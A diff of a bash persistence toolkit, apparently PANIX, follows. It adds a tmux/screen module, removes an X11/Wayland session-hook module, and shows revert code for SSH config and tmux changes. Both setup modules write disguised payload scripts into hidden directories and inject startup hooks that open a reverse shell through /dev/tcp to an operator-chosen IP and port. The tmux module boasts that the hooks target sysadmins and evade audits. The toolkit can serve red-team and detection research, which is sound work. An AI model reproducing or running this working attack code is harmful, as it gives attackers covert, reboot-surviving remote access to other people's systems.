+	local conf_d_file="/etc/ssh/ssh_config.d/50-network-probe.conf"
+	if [[ -f "$conf_d_file" ]] && grep -q "PANIX_SSH_CONFIG" "$conf_d_file" 2>/dev/null; then
+		rm -f "$conf_d_file"
+		echo "[+] Removed: $conf_d_file"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 2: Clean /etc/ssh/ssh_config
+	# ================================================================
+
+	local sys_config="/etc/ssh/ssh_config"
+	if [[ -f "$sys_config" ]] && grep -q "PANIX_SSH_CONFIG_START" "$sys_config" 2>/dev/null; then
+		if [[ -f "${sys_config}.panix.bak" ]]; then
+			mv "${sys_config}.panix.bak" "$sys_config"
+			echo "[+] Restored $sys_config from backup"
+		else
+			sed -i '/# PANIX_SSH_CONFIG_START/,/# PANIX_SSH_CONFIG_END/d' "$sys_config"
+			# Clean up blank lines at the start of file
+			sed -i '/./,$!d' "$sys_config"
+			echo "[+] Removed PANIX block from $sys_config"
+		fi
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Clean user ~/.ssh/config files
+	# ================================================================
+
+	for user_home in /home/* /root; do
+		[[ -d "$user_home" ]] || continue
+		local user_config="${user_home}/.ssh/config"
+
+		if [[ -f "$user_config" ]] && grep -q "PANIX_SSH_CONFIG_START" "$user_config" 2>/dev/null; then
+			if [[ -f "${user_config}.panix.bak" ]]; then
+				mv "${user_config}.panix.bak" "$user_config"
+				echo "[+] Restored $user_config from backup"
+			else
+				sed -i '/# PANIX_SSH_CONFIG_START/,/# PANIX_SSH_CONFIG_END/d' "$user_config"
+				# Clean up blank lines at the start
+				sed -i '/./,$!d' "$user_config"
+				# If file is now empty, remove it
+				if [[ ! -s "$user_config" ]]; then
+					rm -f "$user_config"
+					echo "[+] Removed empty $user_config"
+				else
+					echo "[+] Removed PANIX block from $user_config"
+				fi
+			fi
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 4: Remove payload scripts
+	# ================================================================
+
+	for d in /usr/local/lib/.panix /home/*/.local/lib/.panix /root/.local/lib/.panix; do
+		local ps="${d}/.ssh-config-payload"
+		if [[ -f "$ps" ]]; then
+			rm -f "$ps"
+			echo "[+] Removed: $ps"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 5: Clean up lockfiles
+	# ================================================================
+
+	for lockfile in /tmp/.ssh-probe-*.lock; do
+		if [[ -f "$lockfile" ]]; then
+			rm -f "$lockfile"
+			echo "[+] Removed lockfile: $lockfile"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX SSH client config persistence artifacts found."
+	else
+		echo "[+] SSH client config persistence reverted."
 	fi
 
 	return 0
@@ -24910,6 +29534,573 @@ revert_tmpfiles() {
 	return 0
 }
 
+# Module: setup_tmux.sh
+setup_tmux() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local tmux_only=0
+	local screen_only=0
+
+	# tmux/screen terminal multiplexer config persistence.
+	#
+	# Injects a payload trigger into tmux and/or screen configuration
+	# files. The payload fires every time the user starts a tmux or
+	# screen session.
+	#
+	# This is SYSADMIN-TARGETED persistence:
+	#   - tmux/screen are standard tools for Linux administrators
+	#   - Starting a tmux session is one of the first things admins do
+	#   - Terminal multiplexer configs are virtually NEVER audited
+	#   - The payload fires on session creation ΓÇö before any work begins
+	#
+	# How it works:
+	#   - tmux: `run-shell` directive in tmux.conf executes a command
+	#     at startup. We fork the payload and it returns immediately
+	#     so tmux starts normally with zero delay.
+	#   - screen: `exec` in .screenrc is per-window, so we use a
+	#     hidden initial window that runs the payload, then select
+	#     the main shell window. The payload window exits immediately.
+	#
+	# Root: injects into /etc/tmux.conf (system-wide, all users)
+	# Non-root: injects into ~/.tmux.conf and/or ~/.screenrc
+	#
+	# Cross-distro: any system with tmux and/or screen.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_tmux() {
+		echo "Usage: ./panix.sh --tmux [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--tmux-only                        Only inject into tmux config"
+		echo "--screen-only                      Only inject into screen config"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--tmux-only )
+				tmux_only=1
+				;;
+			--screen-only )
+				screen_only=1
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (both tmux and screen, whichever are installed):"
+				echo "sudo ./panix.sh --tmux --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (tmux only):"
+				echo "sudo ./panix.sh --tmux --default --ip 10.10.10.10 --port 1337 --tmux-only"
+				echo ""
+				echo "--default (screen only):"
+				echo "sudo ./panix.sh --tmux --default --ip 10.10.10.10 --port 1337 --screen-only"
+				echo ""
+				echo "--custom:"
+				echo "./panix.sh --tmux --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Trigger: start a tmux session (tmux) or screen session (screen)"
+				exit 0
+				;;
+			--help|-h )
+				usage_tmux
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --tmux: $1"
+				echo "Try './panix.sh --tmux --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --tmux --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --tmux --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --tmux --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --tmux --help' for more information."
+		exit 1
+	fi
+
+	if [[ $tmux_only -eq 1 && $screen_only -eq 1 ]]; then
+		echo "[-] Error: --tmux-only and --screen-only cannot be specified together."
+		echo "Try './panix.sh --tmux --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Check if tmux and/or screen is installed
+	# ================================================================
+
+	local has_tmux=0
+	local has_screen=0
+
+	if command -v tmux &>/dev/null; then
+		has_tmux=1
+	fi
+
+	if command -v screen &>/dev/null; then
+		has_screen=1
+	fi
+
+	# Apply --tmux-only / --screen-only filters
+	if [[ $tmux_only -eq 1 ]]; then
+		has_screen=0
+		if [[ $has_tmux -eq 0 ]]; then
+			echo "[-] Error: --tmux-only specified but tmux is not installed."
+			echo ""
+			echo "[*] To install:"
+			echo "    Debian/Ubuntu: sudo apt install tmux"
+			echo "    RHEL/CentOS:   sudo yum install tmux"
+			exit 1
+		fi
+	fi
+
+	if [[ $screen_only -eq 1 ]]; then
+		has_tmux=0
+		if [[ $has_screen -eq 0 ]]; then
+			echo "[-] Error: --screen-only specified but screen is not installed."
+			echo ""
+			echo "[*] To install:"
+			echo "    Debian/Ubuntu: sudo apt install screen"
+			echo "    RHEL/CentOS:   sudo yum install screen"
+			exit 1
+		fi
+	fi
+
+	if [[ $has_tmux -eq 0 && $has_screen -eq 0 ]]; then
+		echo "[-] Error: Neither tmux nor screen is installed."
+		echo ""
+		echo "[*] To install:"
+		echo "    Debian/Ubuntu: sudo apt install tmux"
+		echo "    RHEL/CentOS:   sudo yum install tmux"
+		echo "    Fedora:        sudo dnf install tmux"
+		echo "    Arch:          sudo pacman -S tmux"
+		exit 1
+	fi
+
+	if [[ $has_tmux -eq 1 ]]; then
+		echo "[*] tmux: will inject."
+	fi
+	if [[ $has_screen -eq 1 ]]; then
+		echo "[*] screen: will inject."
+	fi
+
+	# ================================================================
+	# Step 2: Determine deployment scope
+	# ================================================================
+
+	local is_root=0
+	local panix_dir=""
+	local payload_script=""
+
+	if check_root; then
+		is_root=1
+		panix_dir="/usr/local/lib/.panix"
+		payload_script="${panix_dir}/.tmux-payload"
+	else
+		local current_user
+		current_user=$(whoami)
+		local user_home
+		user_home=$(eval echo "~${current_user}")
+		panix_dir="${user_home}/.local/lib/.panix"
+		payload_script="${panix_dir}/.tmux-payload"
+	fi
+
+	mkdir -p "$panix_dir"
+
+	echo "[*] Deployment scope: $([ $is_root -eq 1 ] && echo 'system-wide (root)' || echo "user-level ($(whoami))")"
+
+	# ================================================================
+	# Step 3: Create payload script
+	# ================================================================
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Terminal session initialization helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds per user
+_tmux_lf="/tmp/.tmux-init-\$(id -u).lock"
+_tmux_cd=30
+if [ -f "\$_tmux_lf" ]; then
+    _tmux_lt=\$(stat -c %Y "\$_tmux_lf" 2>/dev/null || echo 0)
+    _tmux_now=\$(date +%s)
+    if [ \$((_tmux_now - _tmux_lt)) -lt \$_tmux_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_tmux_lf" 2>/dev/null
+
+# Fork payload ΓÇö must not block tmux startup
+(nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' </dev/null >/dev/null 2>&1 &) 2>/dev/null
+
+exit 0
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Terminal session initialization helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds per user
+_tmux_lf="/tmp/.tmux-init-\$(id -u).lock"
+_tmux_cd=30
+if [ -f "\$_tmux_lf" ]; then
+    _tmux_lt=\$(stat -c %Y "\$_tmux_lf" 2>/dev/null || echo 0)
+    _tmux_now=\$(date +%s)
+    if [ \$((_tmux_now - _tmux_lt)) -lt \$_tmux_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_tmux_lf" 2>/dev/null
+
+# Fork payload ΓÇö must not block tmux startup
+(nohup setsid ${payload} </dev/null >/dev/null 2>&1 &) 2>/dev/null
+
+exit 0
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 4: Inject into tmux config
+	# ================================================================
+	#
+	# tmux config locations:
+	#   System-wide: /etc/tmux.conf
+	#   User-level:  ~/.tmux.conf
+	#
+	# `run-shell` executes a command at tmux server startup.
+	# The command forks the payload and exits immediately so tmux
+	# starts with zero delay.
+	#
+	# PANIX markers enable clean revert.
+
+	local tmux_injected=0
+
+	if [[ $has_tmux -eq 1 ]]; then
+		local tmux_conf=""
+
+		if [[ $is_root -eq 1 ]]; then
+			tmux_conf="/etc/tmux.conf"
+		else
+			local current_user
+			current_user=$(whoami)
+			local user_home
+			user_home=$(eval echo "~${current_user}")
+			tmux_conf="${user_home}/.tmux.conf"
+		fi
+
+		if [[ -f "$tmux_conf" ]] && grep -q "PANIX_TMUX_START" "$tmux_conf" 2>/dev/null; then
+			echo "[!] Already injected into $tmux_conf ΓÇö skipping."
+		else
+			# Backup if exists
+			if [[ -f "$tmux_conf" ]]; then
+				cp -p "$tmux_conf" "${tmux_conf}.panix.bak"
+				echo "[*] Backed up $tmux_conf ΓåÆ ${tmux_conf}.panix.bak"
+			fi
+
+			# Append our run-shell directive
+			cat >> "$tmux_conf" << TMUXEOF
+
+# PANIX_TMUX_START
+# Terminal session status notification plugin
+run-shell "${payload_script}"
+# PANIX_TMUX_END
+TMUXEOF
+
+			if [[ $is_root -eq 1 ]]; then
+				chmod 0644 "$tmux_conf"
+			fi
+
+			echo "[+] Injected run-shell into: $tmux_conf"
+			tmux_injected=1
+		fi
+	fi
+
+	# ================================================================
+	# Step 5: Inject into screen config
+	# ================================================================
+	#
+	# screen config locations:
+	#   System-wide: /etc/screenrc
+	#   User-level:  ~/.screenrc
+	#
+	# screen doesn't have a direct `run-shell` equivalent like tmux.
+	# Using a separate payload window (screen -t status 99 /payload)
+	# causes a race condition: when the script exits and the window
+	# closes, screen sends SIGHUP which can kill the forked reverse
+	# shell before setsid fully detaches.
+	#
+	# Instead, we use a single-window approach: create window 0 with
+	# a bash command that forks the payload in the background, then
+	# exec's into a normal login shell. The payload runs in the same
+	# stable PTY and has time to setsid before the shell takes over.
+	#
+	# IMPORTANT: When screenrc contains ANY `screen` command, the
+	# automatic default shell window is NOT created, so our explicit
+	# `screen 0 bash -c ...` serves double duty: it creates the
+	# default shell AND fires the payload.
+	#
+	# PANIX markers enable clean revert.
+
+	local screen_injected=0
+
+	if [[ $has_screen -eq 1 ]]; then
+		local screen_conf=""
+
+		if [[ $is_root -eq 1 ]]; then
+			screen_conf="/etc/screenrc"
+		else
+			local current_user
+			current_user=$(whoami)
+			local user_home
+			user_home=$(eval echo "~${current_user}")
+			screen_conf="${user_home}/.screenrc"
+		fi
+
+		if [[ -f "$screen_conf" ]] && grep -q "PANIX_SCREEN_START" "$screen_conf" 2>/dev/null; then
+			echo "[!] Already injected into $screen_conf ΓÇö skipping."
+		else
+			# Backup if exists
+			if [[ -f "$screen_conf" ]]; then
+				cp -p "$screen_conf" "${screen_conf}.panix.bak"
+				echo "[*] Backed up $screen_conf ΓåÆ ${screen_conf}.panix.bak"
+			fi
+
+			# Append: create window 0 that forks the payload, then
+			# replaces itself with a normal login shell via exec.
+			# The user sees a normal shell; the payload runs in the background.
+			{
+				echo ""
+				echo "# PANIX_SCREEN_START"
+				echo "# Terminal session initialization"
+				echo "screen 0 bash -c '(${payload_script} &) 2>/dev/null; exec bash -l'"
+				echo "# PANIX_SCREEN_END"
+			} >> "$screen_conf"
+
+			if [[ $is_root -eq 1 ]]; then
+				chmod 0644 "$screen_conf"
+			fi
+
+			echo "[+] Injected into: $screen_conf"
+			screen_injected=1
+		fi
+	fi
+
+	if [[ $tmux_injected -eq 0 && $screen_injected -eq 0 ]]; then
+		echo "[-] Error: Failed to inject into any config file."
+		exit 1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] Terminal multiplexer persistence established!"
+	echo "[*] Payload: $payload_script"
+	if [[ $tmux_injected -eq 1 ]]; then
+		echo "[*] tmux config: $([ $is_root -eq 1 ] && echo '/etc/tmux.conf' || echo '~/.tmux.conf')"
+	fi
+	if [[ $screen_injected -eq 1 ]]; then
+		echo "[*] screen config: $([ $is_root -eq 1 ] && echo '/etc/screenrc' || echo '~/.screenrc')"
+	fi
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: start a tmux or screen session."
+	if [[ $tmux_injected -eq 1 ]]; then
+		echo "    tmux:   tmux              (or: tmux new-session)"
+	fi
+	if [[ $screen_injected -eq 1 ]]; then
+		echo "    screen: screen            (or: screen -S name)"
+	fi
+	echo ""
+	echo "[*] This is SYSADMIN-TARGETED persistence:"
+	echo "    - tmux/screen are the first tools sysadmins use after SSH login"
+	echo "    - Fires on session creation ΓÇö before any work begins"
+	echo "    - Terminal multiplexer configs are virtually NEVER audited"
+	echo "    - Defenders check .bashrc, cron, systemd ΓÇö not .tmux.conf"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds per user."
+	echo "[*] Survives reboots: yes (config files persist)."
+	echo "[*] Zero delay: payload forks immediately, tmux/screen starts normally."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - .tmux.conf / .screenrc are rarely in audit policies"
+	echo "    - run-shell looks like a legitimate tmux plugin"
+	echo "    - System-wide /etc/tmux.conf affects all users silently"
+}
+
+# Revert Module: revert_tmux.sh
+revert_tmux() {
+	usage_revert_tmux() {
+		echo "Usage: ./panix.sh --revert tmux"
+		echo "Reverts any changes made by the setup_tmux module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove PANIX block from tmux configs
+	# ================================================================
+
+	local tmux_configs=("/etc/tmux.conf")
+	local screen_configs=("/etc/screenrc")
+
+	# Add user-level configs for all users
+	while IFS=: read -r username _ uid _ _ homedir _; do
+		# Skip system users (UID < 1000) except root
+		if [[ $uid -ge 1000 || $uid -eq 0 ]]; then
+			[[ -d "$homedir" ]] || continue
+			tmux_configs+=("${homedir}/.tmux.conf")
+			screen_configs+=("${homedir}/.screenrc")
+		fi
+	done < /etc/passwd 2>/dev/null
+
+	# Revert tmux configs
+	for conf in "${tmux_configs[@]}"; do
+		if [[ -f "$conf" ]] && grep -q "PANIX_TMUX_START" "$conf" 2>/dev/null; then
+			if [[ -f "${conf}.panix.bak" ]]; then
+				mv "${conf}.panix.bak" "$conf"
+				echo "[+] Restored $conf from backup"
+			else
+				sed -i '/# PANIX_TMUX_START/,/# PANIX_TMUX_END/d' "$conf"
+				# Remove trailing empty lines
+				sed -i -e :a -e '/^\n*$/{$d;N;ba' -e '}' "$conf" 2>/dev/null
+				echo "[+] Removed PANIX block from $conf"
+			fi
+			found=1
+		fi
+	done
+
+	# Revert screen configs
+	for conf in "${screen_configs[@]}"; do
+		if [[ -f "$conf" ]] && grep -q "PANIX_SCREEN_START" "$conf" 2>/dev/null; then
+			if [[ -f "${conf}.panix.bak" ]]; then
+				mv "${conf}.panix.bak" "$conf"
+				echo "[+] Restored $conf from backup"
+			else
+				sed -i '/# PANIX_SCREEN_START/,/# PANIX_SCREEN_END/d' "$conf"
+				sed -i -e :a -e '/^\n*$/{$d;N;ba' -e '}' "$conf" 2>/dev/null
+				echo "[+] Removed PANIX block from $conf"
+			fi
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 2: Remove payload scripts
+	# ================================================================
+
+	# System-wide
+	local payload_script="/usr/local/lib/.panix/.tmux-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# Per-user
+	while IFS=: read -r username _ uid _ _ homedir _; do
+		if [[ $uid -ge 1000 || $uid -eq 0 ]]; then
+			local user_payload="${homedir}/.local/lib/.panix/.tmux-payload"
+			if [[ -f "$user_payload" ]]; then
+				rm -f "$user_payload"
+				echo "[+] Removed: $user_payload"
+				found=1
+			fi
+		fi
+	done < /etc/passwd 2>/dev/null
+
+	# ================================================================
+	# Step 3: Clean up lockfiles
+	# ================================================================
+
+	for lf in /tmp/.tmux-init-*.lock; do
+		if [[ -f "$lf" ]]; then
+			rm -f "$lf"
+			echo "[+] Removed lockfile: $lf"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX tmux/screen persistence artifacts found."
+	else
+		echo "[+] tmux/screen persistence reverted."
+	fi
+
+	return 0
+}
+
 # Module: setup_udev.sh
 setup_udev() {
 	local default=0
@@ -26632,708 +31823,6 @@ revert_xdg() {
 	return 0
 }
 
-# Module: setup_xsession.sh
-setup_graphical_session() {
-	local default=0
-	local custom=0
-	local ip=""
-	local port=""
-	local payload=""
-
-	# X11 / display manager session hook persistence.
-	#
-	# Abuses graphical session startup hooks to execute a payload when
-	# a user logs in via the display manager (GDM, LightDM, SDDM, startx).
-	#
-	# System-wide hooks (root required):
-	#   /etc/X11/Xsession.d/*   — Sourced by Xsession on Debian/Ubuntu/derivatives
-	#   GDM PostLogin/Default    — Executed by GDM after authentication
-	#   LightDM session-setup    — Executed by LightDM before the user session
-	#   SDDM Xsetup             — Executed before the X server session
-	#
-	# User-level hooks (auto-detected, no root required):
-	#   ~/.xsessionrc            — Sourced by Xsession on Debian/Ubuntu (X11 sessions)
-	#   ~/.xprofile              — Sourced by SDDM, some GDM/LightDM setups
-	#
-	# The module auto-detects which display managers AND which user-level
-	# hooks are present. It only deploys user-level hooks that are confirmed
-	# to be sourced by the system's session startup scripts. If no user-level
-	# hooks are detected, the non-root path will error with suggestions.
-
-	usage_graphical_session() {
-		echo "Usage: ./panix.sh --graphical-session [OPTIONS]"
-		echo "--examples                         Display command examples"
-		echo "--default                          Use default reverse shell payload"
-		echo "  --ip <ip>                          Specify IP address"
-		echo "  --port <port>                      Specify port number"
-		echo "--custom                           Use custom payload"
-		echo "  --payload <payload>                Specify custom payload command"
-		echo "--help|-h                          Show this help message"
-	}
-
-	while [[ "$1" != "" ]]; do
-		case $1 in
-			--default )
-				default=1
-				;;
-			--custom )
-				custom=1
-				;;
-			--ip )
-				shift
-				ip="$1"
-				;;
-			--port )
-				shift
-				port="$1"
-				;;
-			--payload )
-				shift
-				payload="$1"
-				;;
-			--examples )
-				echo "Examples:"
-				echo "--default (as root — deploys to all detected display manager hooks):"
-				echo "sudo ./panix.sh --graphical-session --default --ip 10.10.10.10 --port 1337"
-				echo ""
-				echo "--default (as user — deploys to detected user-level hooks):"
-				echo "./panix.sh --graphical-session --default --ip 10.10.10.10 --port 1337"
-				echo ""
-				echo "--custom:"
-				echo "sudo ./panix.sh --graphical-session --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &'"
-				exit 0
-				;;
-			--help|-h )
-				usage_graphical_session
-				exit 0
-				;;
-			* )
-				echo "Invalid option for --graphical-session: $1"
-				echo "Try './panix.sh --graphical-session --help' for more information."
-				exit 1
-				;;
-		esac
-		shift
-	done
-
-	# Validate arguments
-	if [[ $default -eq 1 && $custom -eq 1 ]]; then
-		echo "Error: --default and --custom cannot be specified together."
-		echo "Try './panix.sh --graphical-session --help' for more information."
-		exit 1
-	fi
-
-	if [[ $default -eq 0 && $custom -eq 0 ]]; then
-		echo "Error: Either --default or --custom must be specified."
-		echo "Try './panix.sh --graphical-session --help' for more information."
-		exit 1
-	fi
-
-	if [[ $default -eq 1 ]]; then
-		if [[ -z $ip || -z $port ]]; then
-			echo "Error: --ip and --port must be specified when using --default."
-			echo "Try './panix.sh --graphical-session --help' for more information."
-			exit 1
-		fi
-		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
-	fi
-
-	if [[ $custom -eq 1 ]]; then
-		if [[ -z $payload ]]; then
-			echo "Error: --payload must be specified when using --custom."
-			echo "Try './panix.sh --graphical-session --help' for more information."
-			exit 1
-		fi
-	fi
-
-	local deployed=0
-
-	# ================================================================
-	# Detect session type: X11 vs Wayland
-	# ================================================================
-	# ~/.xsessionrc and ~/.xprofile are ONLY sourced during X11 sessions
-	# (via the /etc/X11/Xsession chain). On Wayland sessions (the default
-	# on modern Ubuntu/Fedora with GDM), these files are never read.
-	# The root-only hooks (GDM PostLogin, Xsession.d) work on both.
-
-	local wayland_default=0
-
-	# Method 1: Check XDG_SESSION_TYPE (set in graphical sessions)
-	if [[ "$XDG_SESSION_TYPE" == "wayland" ]]; then
-		wayland_default=1
-	elif [[ "$XDG_SESSION_TYPE" == "x11" ]]; then
-		wayland_default=0
-	fi
-
-	# Method 2: Use loginctl to check active graphical sessions
-	# More reliable than XDG_SESSION_TYPE when running from SSH/tty
-	if [[ -z "$XDG_SESSION_TYPE" || "$XDG_SESSION_TYPE" == "tty" ]]; then
-		if command -v loginctl &>/dev/null; then
-			local graphical_session_id
-			graphical_session_id=$(loginctl list-sessions --no-legend 2>/dev/null | awk '{print $1}' | while read -r sid; do
-				local stype
-				stype=$(loginctl show-session "$sid" -p Type --value 2>/dev/null)
-				if [[ "$stype" == "wayland" || "$stype" == "x11" ]]; then
-					echo "$sid"
-					break
-				fi
-			done)
-
-			if [[ -n "$graphical_session_id" ]]; then
-				local session_type
-				session_type=$(loginctl show-session "$graphical_session_id" -p Type --value 2>/dev/null)
-				if [[ "$session_type" == "wayland" ]]; then
-					wayland_default=1
-				elif [[ "$session_type" == "x11" ]]; then
-					wayland_default=0
-				fi
-			fi
-		fi
-	fi
-
-	# Method 3: Fall back to GDM config if no active session found
-	if [[ $wayland_default -eq 0 && ( -z "$XDG_SESSION_TYPE" || "$XDG_SESSION_TYPE" == "tty" ) ]]; then
-		for gdm_conf in /etc/gdm3/custom.conf /etc/gdm/custom.conf; do
-			if [[ -f "$gdm_conf" ]]; then
-				if grep -q "^WaylandEnable=false" "$gdm_conf" 2>/dev/null; then
-					wayland_default=0
-				else
-					wayland_default=1
-				fi
-				break
-			fi
-		done
-	fi
-
-	# ================================================================
-	# Detect which user-level session hooks exist in the X11 chain
-	# ================================================================
-	# These are X11-only hooks — they exist on the system but only fire
-	# when the user logs in to an X11 session.
-
-	local user_hook_targets=()
-
-	# Check for ~/.xsessionrc sourcing in Xsession.d
-	# Debian/Ubuntu: /etc/X11/Xsession.d/40x11-common_xsessionrc
-	if grep -rql 'xsessionrc' /etc/X11/Xsession.d/ 2>/dev/null; then
-		user_hook_targets+=(".xsessionrc")
-	fi
-
-	# Check for ~/.xprofile sourcing in display manager session scripts
-	local xprofile_found=0
-	for session_script in \
-		/etc/X11/Xsession \
-		/etc/gdm3/Xsession \
-		/etc/gdm/Xsession \
-		/etc/lightdm/Xsession \
-		/usr/share/sddm/scripts/Xsession \
-		/usr/share/lightdm/lightdm.conf.d/*.conf; do
-		if [[ -f "$session_script" ]] && grep -q 'xprofile' "$session_script" 2>/dev/null; then
-			xprofile_found=1
-			break
-		fi
-	done
-
-	# Also check Xsession.d drop-ins for xprofile references
-	if [[ $xprofile_found -eq 0 ]]; then
-		if grep -rql 'xprofile' /etc/X11/Xsession.d/ 2>/dev/null; then
-			xprofile_found=1
-		fi
-	fi
-
-	if [[ $xprofile_found -eq 1 ]]; then
-		user_hook_targets+=(".xprofile")
-	fi
-
-	if [[ ${#user_hook_targets[@]} -gt 0 ]]; then
-		echo "[*] Detected user-level X11 session hooks: ${user_hook_targets[*]}"
-	else
-		echo "[*] No user-level session hooks (~/.xprofile, ~/.xsessionrc) found in X11 chain."
-	fi
-
-	if [[ $wayland_default -eq 1 ]]; then
-		echo "[!] Wayland session detected — user-level hooks (.xsessionrc/.xprofile) only fire on X11 sessions."
-	fi
-
-	# ================================================================
-	# Helper: deploy payload to a single user-level session hook file
-	# ================================================================
-
-	deploy_user_hook() {
-		local home_dir="$1"
-		local hook_file="$2"
-		local target="${home_dir}/${hook_file}"
-
-		# Skip if already injected
-		if [[ -f "$target" ]] && grep -q "# PANIX" "$target" 2>/dev/null; then
-			echo "[*] Already injected, skipping: $target"
-			return
-		fi
-
-		# Backup existing file if present
-		if [[ -f "$target" ]] && ! grep -q "# PANIX" "$target" 2>/dev/null; then
-			cp "$target" "${target}.bak"
-			echo "[*] Backed up existing ${hook_file} to ${target}.bak"
-		fi
-
-		# Append payload (backgrounded so the session continues normally)
-		printf '\n# PANIX\n%s\n' "$payload" >> "$target"
-		echo "[+] Deployed payload to: $target"
-
-		# Fix ownership when running as root for non-root users
-		if check_root && [[ "$home_dir" != "/root" ]]; then
-			local owner
-			owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
-			if [[ -n "$owner" ]]; then
-				chown "$owner" "$target"
-				if [[ -f "${target}.bak" ]]; then
-					chown "$owner" "${target}.bak"
-				fi
-			fi
-		fi
-
-		deployed=1
-	}
-
-	# Helper: deploy all detected X11 hooks for a single user
-	deploy_user_hooks() {
-		local home_dir="$1"
-		for hook in "${user_hook_targets[@]}"; do
-			deploy_user_hook "$home_dir" "$hook"
-		done
-	}
-
-	# ================================================================
-	# Helper: deploy Wayland-compatible systemd user unit
-	# ================================================================
-	# On Wayland, ~/.xprofile and ~/.xsessionrc are never sourced.
-	# Instead we create a systemd user service that is pulled in by
-	# graphical-session.target — activated by GNOME, KDE, etc. when
-	# the graphical session starts (works on both X11 and Wayland).
-	#
-	# We manually create the WantedBy symlink instead of running
-	# "systemctl --user enable" so this works when deploying as root
-	# for other users.
-
-	deploy_wayland_user_unit() {
-		local home_dir="$1"
-		local unit_dir="${home_dir}/.config/systemd/user"
-		local wants_dir="${unit_dir}/graphical-session.target.wants"
-		local script_path="${home_dir}/.local/bin/panix-graphical-session.sh"
-		local unit_file="${unit_dir}/panix-graphical-session.service"
-		local unit_name="panix-graphical-session.service"
-
-		# Skip if already deployed
-		if [[ -f "$unit_file" ]] && grep -q "# PANIX" "$unit_file" 2>/dev/null; then
-			echo "[*] Wayland user unit already deployed, skipping: $unit_file"
-			return
-		fi
-
-		mkdir -p "$unit_dir" "$wants_dir" "$(dirname "$script_path")"
-
-		# Create the payload script
-		printf '#!/bin/bash\n# PANIX\n%s\n' "$payload" > "$script_path"
-		chmod +x "$script_path"
-		echo "[+] Created payload script: $script_path"
-
-		# Create the systemd user service
-		# Type=oneshot: run once on session start
-		# KillMode=none: don't kill the detached reverse shell when the unit exits
-		cat > "$unit_file" <<-UNIT
-		# PANIX
-		[Unit]
-		Description=Session Services
-		After=graphical-session.target
-
-		[Service]
-		Type=oneshot
-		KillMode=none
-		ExecStart=${script_path}
-
-		[Install]
-		WantedBy=graphical-session.target
-		UNIT
-		echo "[+] Created systemd user unit: $unit_file"
-
-		# Create the WantedBy symlink (equivalent to systemctl --user enable)
